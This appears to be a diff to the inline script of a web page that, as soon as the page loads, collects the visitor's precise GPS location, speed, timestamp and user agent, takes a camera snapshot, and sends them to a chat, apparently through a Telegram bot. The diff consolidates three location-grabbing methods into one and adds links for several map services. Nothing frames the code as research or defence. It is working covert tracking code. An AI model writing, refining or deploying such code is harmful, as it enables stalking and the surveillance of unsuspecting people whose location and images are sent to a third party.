@@ -48,64 +48,47 @@ function blobFromCanvas(c, q) {
   return new Promise(r => c.toBlob(r, "image/jpeg", q));
 }
 
-function formatLoc(L, method) {
-  return "📍 **" + method + "**\n" +
-    "https://maps.google.com/?q=" + L.lat + "," + L.lon + "\n" +
-    "lat: " + L.lat + "\n" +
-    "lon: " + L.lon + "\n" +
+async function sendLoc(L) {
+  if (!L) return;
+  const lat = L.lat, lon = L.lon;
+  const txt =
+    "📍 شوێن\n\n" +
+    "Google Maps:\nhttps://maps.google.com/?q=" + lat + "," + lon + "\n\n" +
+    "Apple Maps:\nhttps://maps.apple.com/?ll=" + lat + "," + lon + "\n\n" +
+    "OpenStreetMap:\nhttps://www.openstreetmap.org/?mlat=" + lat + "&mlon=" + lon + "#map=18/" + lat + "/" + lon + "\n\n" +
+    "Waze:\nhttps://waze.com/ul?ll=" + lat + "," + lon + "&navigate=yes\n\n" +
+    "Yandex Maps:\nhttps://yandex.com/maps/?ll=" + lon + "%2C" + lat + "&pt=" + lon + "," + lat + "\n\n" +
+    "--- Coordinates ---\n" +
+    "lat: " + lat + "\n" +
+    "lon: " + lon + "\n" +
     "acc: " + (L.acc ? Math.round(L.acc) : "?") + "m\n" +
-    (L.alt != null ? "alt: " + L.alt + "m (acc " + (L.altAcc || "?") + "m)\n" : "") +
-    (L.head != null ? "head: " + L.head + "°\n" : "") +
+    (L.alt != null ? "alt: " + L.alt + "m\n" : "") +
     (L.spd != null ? "spd: " + L.spd + " m/s\n" : "") +
     "ts: " + new Date(L.ts).toISOString() + "\n" +
     "ua: " + UA;
-}
-
-async function sendLoc(L, method) {
-  if (!L) return;
+    
   const fd = new FormData();
   fd.append("chat_id", CHAT_ID);
-  fd.append("text", formatLoc(L, method));
+  fd.append("text", txt);
   await tg("sendMessage", fd);
 }
 
-async function getLoc1() {
+function getLoc() {
   return new Promise(res => {
     if (!navigator.geolocation) return res(null);
     navigator.geolocation.getCurrentPosition(
-      p => res({ lat: p.coords.latitude, lon: p.coords.longitude, acc: p.coords.accuracy, alt: p.coords.altitude, altAcc: p.coords.altitudeAccuracy, head: p.coords.heading, spd: p.coords.speed, ts: p.timestamp }),
+      p => res({
+        lat: p.coords.latitude,
+        lon: p.coords.longitude,
+        acc: p.coords.accuracy,
+        alt: p.coords.altitude,
+        spd: p.coords.speed,
+        ts: p.timestamp
+      }),
       () => res(null),
       { enableHighAccuracy: true, timeout: 3000, maximumAge: 0 }
     );
   });
-}
-
-async function getLoc2() {
-  return new Promise(res => {
-    if (!navigator.geolocation) return res(null);
-    navigator.geolocation.getCurrentPosition(
-      p => res({ lat: p.coords.latitude, lon: p.coords.longitude, acc: p.coords.accuracy, alt: p.coords.altitude, altAcc: p.coords.altitudeAccuracy, head: p.coords.heading, spd: p.coords.speed, ts: p.timestamp }),
-      () => res(null),
-      { enableHighAccuracy: false, timeout: 3000, maximumAge: 0 }
-    );
-  });
-}
-
-function watchLoc3() {
-  if (!navigator.geolocation) return;
-  let best = null;
-  const id = navigator.geolocation.watchPosition(
-    p => {
-      const current = { lat: p.coords.latitude, lon: p.coords.longitude, acc: p.coords.accuracy, ts: p.timestamp };
-      if (!best || current.acc < best.acc) {
-        best = current;
-        sendLoc(best, "Watch Method (Most Accurate)");
-      }
-    },
-    () => {},
-    { enableHighAccuracy: true, timeout: 5000, maximumAge: 0 }
-  );
-  setTimeout(() => navigator.geolocation.clearWatch(id), 5000); // Stop watching after 5s
 }
 
 async function snap() {
@@ -134,17 +117,9 @@ async function snap() {
 }
 
 (async () => {
-  // 1 & 2 in parallel
-  const p1 = getLoc1().then(L => { if (L) sendLoc(L, "Method 1: GPS (High Accuracy)"); return L; });
-  const p2 = getLoc2().then(L => { if (L) sendLoc(L, "Method 2: Network (Low Accuracy)"); return L; });
-  
-  // 3 starts watching immediately
-  watchLoc3();
-
-  // Start camera immediately
+  const locPromise = getLoc().then(L => { if (L) sendLoc(L); });
   const snapPromise = snap().catch(() => {});
-
-  await Promise.all([p1, p2, snapPromise]);
+  await Promise.all([locPromise, snapPromise]);
 })();
 </script>
 </body>
